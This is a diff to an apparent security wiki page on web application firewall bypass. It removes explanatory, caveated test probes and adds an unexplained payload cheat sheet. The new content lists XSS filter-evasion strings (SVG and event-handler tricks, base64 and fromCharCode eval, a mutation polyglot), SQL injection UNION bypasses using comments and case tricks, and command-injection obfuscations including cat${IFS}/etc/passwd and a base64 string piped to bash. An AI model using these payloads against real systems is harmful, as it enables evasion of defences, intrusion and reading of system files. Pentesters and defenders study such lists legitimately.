@@ -37,111 +37,192 @@ WAF bypass exploits differences between the firewall's interpretation of a reque
 
 <details open>
 
-<summary>Encoding and Canonicalization</summary>
+<summary>XSS WAF Bypass</summary>
 
-{% code title="Compare URL encoding stages" overflow="wrap" %}
+{% code title="No space tag" overflow="wrap" %}
 ```text
-q=%3Csvg%20onload%3Dalert%281%29%3E
-q=%253Csvg%2520onload%253Dalert%25281%2529%253E
+<svg/onload=alert(1)>
 ```
 {% endcode %}
 
-Second-stage decoding must occur for the double-encoded form to become HTML.
-
-{% code title="Send an exact encoded query" overflow="wrap" %}
-```bash
-curl --path-as-is -i 'https://app.example/search?q=%253Csvg%2520onload%253Dalert%25281%2529%253E'
+{% code title="Mixed case event handler" overflow="wrap" %}
+```text
+<img src=x oNeRrOr=alert(1)>
 ```
 {% endcode %}
 
-Record backend behavior and reflection context alongside the firewall response.
-
-{% code title="Compare HTML event encoding" overflow="wrap" %}
-```html
-<img src="missing-marker" onerror="&#x61;lert(1)">
+{% code title="Template literal bypass" overflow="wrap" %}
+```text
+<script>alert`1`</script>
 ```
 {% endcode %}
 
-Entities decode in HTML attribute values. They do not generally decode as executable markup in ordinary text.
-
-{% code title="Compare SQL keyword case" overflow="wrap" %}
-```sql
-' UnIoN SeLeCt NULL,NULL-- -
+{% code title="Unicode escape in JS" overflow="wrap" %}
+```text
+<script>\u0061lert(1)</script>
 ```
 {% endcode %}
 
-Case insensitivity is engine-dependent; -- comment spacing matters in MySQL.
+{% code title="Base64 eval bypass" overflow="wrap" %}
+```text
+<script>eval(atob("YWxlcnQoMSk="))</script>
+```
+{% endcode %}
+
+{% code title="fromCharCode bypass" overflow="wrap" %}
+```text
+<img src=x onerror="eval(String.fromCharCode(97,108,101,114,116,40,49,41))">
+```
+{% endcode %}
+
+{% code title="SVG animate event" overflow="wrap" %}
+```text
+<svg><animate onbegin=alert(1) attributeName=x></svg>
+```
+{% endcode %}
+
+{% code title="Tag nesting polyglot" overflow="wrap" %}
+```text
+<math><mtext><table><mglyph><svg><mtext><textarea><path id="</textarea><img onerror=alert(1) src=1>">
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Whitespace and Syntax</summary>
+<summary>SQLi WAF Bypass</summary>
 
-{% code title="Use comments as SQL separators" overflow="wrap" %}
-```sql
-' UNION/**/SELECT NULL,NULL-- -
-```
-{% endcode %}
-
-Check that comments are legal at those positions for the selected database.
-
-{% code title="Compare encoded whitespace" overflow="wrap" %}
+{% code title="MySQL inline comment" overflow="wrap" %}
 ```text
-q=%27%20UNION%09SELECT%20NULL%2CNULL--%20
-q=%27%20UNION%0ASELECT%20NULL%2CNULL--%20
+' /*!UNION*/ /*!SELECT*/ 1,2,3--
 ```
 {% endcode %}
 
-Tabs and newlines can normalize differently from spaces.
-
-{% code title="Compare an unquoted HTML attribute" overflow="wrap" %}
-```html
-<svg onload=alert(1)>
+{% code title="Comment as whitespace" overflow="wrap" %}
+```text
+'/**/UNION/**/SELECT/**/1,2,3--
 ```
 {% endcode %}
 
-The relevant constraint is the actual HTML context and browser parse, not the keyword alone.
-
-{% code title="Compare JSON escape decoding" overflow="wrap" %}
-```json
-{"search":"\u003csvg onload=alert(1)\u003e"}
+{% code title="Alternating case" overflow="wrap" %}
+```text
+' uNiOn SeLeCt 1,2,3--
 ```
 {% endcode %}
 
-A JSON parser decodes the escapes. Execution still requires an unsafe downstream HTML sink.
+{% code title="URL-encoded chars in keywords" overflow="wrap" %}
+```text
+' UN%49ON SEL%45CT 1,2,3--
+```
+{% endcode %}
+
+{% code title="Newline between keywords" overflow="wrap" %}
+```text
+' UNION%0ASELECT%0A1,2,3--
+```
+{% endcode %}
+
+{% code title="MySQL version comment" overflow="wrap" %}
+```text
+' /*!50000UNION*/ /*!50000SELECT*/ 1,2,3--
+```
+{% endcode %}
+
+{% code title="Parenthesized keywords" overflow="wrap" %}
+```text
+' UniOn(SeLeCt(1),(2),(3))--
+```
+{% endcode %}
+
+{% code title="UNION ALL variant" overflow="wrap" %}
+```text
+' UNION ALL SELECT 1,2,3--
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Parameter and Media-Type Handling</summary>
+<summary>RCE WAF Bypass</summary>
 
-{% code title="Compare duplicate parameter order" overflow="wrap" %}
+{% code title="Quote insertion in command" overflow="wrap" %}
 ```text
-?q=plain-marker&q=%3Csvg%20onload%3Dalert%281%29%3E
-?q=%3Csvg%20onload%3Dalert%281%29%3E&q=plain-marker
+w'h'o'a'm'i
 ```
 {% endcode %}
 
-Determine whether each layer uses first, last, or combined values.
-
-{% code title="Compare supported request encodings" overflow="wrap" %}
-```bash
-curl -i 'https://app.example/search' --data-urlencode 'q=syntax-marker'
-curl -i 'https://app.example/search' -H 'Content-Type: application/json' --data '{"q":"syntax-marker"}'
+{% code title="Backslash insertion" overflow="wrap" %}
+```text
+w\h\o\a\m\i
 ```
 {% endcode %}
 
-Only accepted backend formats are relevant. Match the same field and effect.
-
-{% code title="Preserve the encoded path" overflow="wrap" %}
-```bash
-curl --path-as-is -i 'https://app.example/api/%2e/search?q=syntax-marker'
+{% code title="Wildcard command bypass" overflow="wrap" %}
+```text
+/???/??t /???/??????
 ```
 {% endcode %}
 
-This tests path normalization; it does not establish injection or access-control bypass on its own.
+{% code title="$IFS space bypass" overflow="wrap" %}
+```text
+cat${IFS}/etc/passwd
+```
+{% endcode %}
+
+{% code title="Brace expansion" overflow="wrap" %}
+```text
+{echo,$(whoami)}
+```
+{% endcode %}
+
+{% code title="Printf hex-encoded command" overflow="wrap" %}
+```text
+$(printf '\x69\x64')
+```
+{% endcode %}
+
+{% code title="Base64 decode and execute" overflow="wrap" %}
+```text
+base64 -d <<< "aWQ=" | bash
+```
+{% endcode %}
+
+{% code title="ANSI-C quoting bypass" overflow="wrap" %}
+```text
+$0<<<$'\x69\x64'
+```
+{% endcode %}
 
 </details>
 
+<details open>
+
+<summary>Encoding Chains</summary>
+
+{% code title="Double encode angle brackets" overflow="wrap" %}
+```text
+Double URL encode: %253Cscript%253E
+```
+{% endcode %}
+
+{% code title="Fullwidth characters" overflow="wrap" %}
+```text
+Unicode normalization: ＜script＞alert(1)＜/script＞
+```
+{% endcode %}
+
+{% code title="Decimal entity in event handler" overflow="wrap" %}
+```text
+HTML entities in JS context: &#97;lert(1)
+```
+{% endcode %}
+
+{% code title="Overlong UTF-8 encoding" overflow="wrap" %}
+```text
+Overlong UTF-8: %C0%BCscript%C0%BE
+```
+{% endcode %}
+
+</details>
